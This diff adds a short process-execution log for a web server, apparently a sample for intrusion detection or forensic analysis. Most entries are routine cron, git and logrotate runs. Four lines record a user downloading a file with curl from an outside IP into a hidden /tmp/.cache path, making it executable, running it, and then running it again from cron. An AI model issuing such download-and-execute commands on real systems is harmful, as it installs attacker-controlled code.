@@ -1,0 +1,7 @@
+2025-11-03T00:30:02Z host=webserver user=root pid=990 ppid=1 cmd="/usr/sbin/cron -f"
+2025-11-03T01:02:12Z host=webserver user=deploy pid=1820 ppid=1803 cmd="/usr/bin/git pull"
+2025-11-03T02:16:30Z host=webserver user=webadmin pid=2301 ppid=2088 cmd="/usr/bin/curl -s http://203.0.113.37/u -o /tmp/.cache/update"
+2025-11-03T02:16:31Z host=webserver user=webadmin pid=2302 ppid=2088 cmd="/bin/chmod +x /tmp/.cache/update"
+2025-11-03T02:16:33Z host=webserver user=webadmin pid=2303 ppid=2088 cmd="/tmp/.cache/update"
+2025-11-03T02:20:00Z host=webserver user=webadmin pid=2410 ppid=990 cmd="/tmp/.cache/update"
+2025-11-03T06:05:00Z host=webserver user=root pid=3101 ppid=1 cmd="/usr/sbin/logrotate /etc/logrotate.conf"
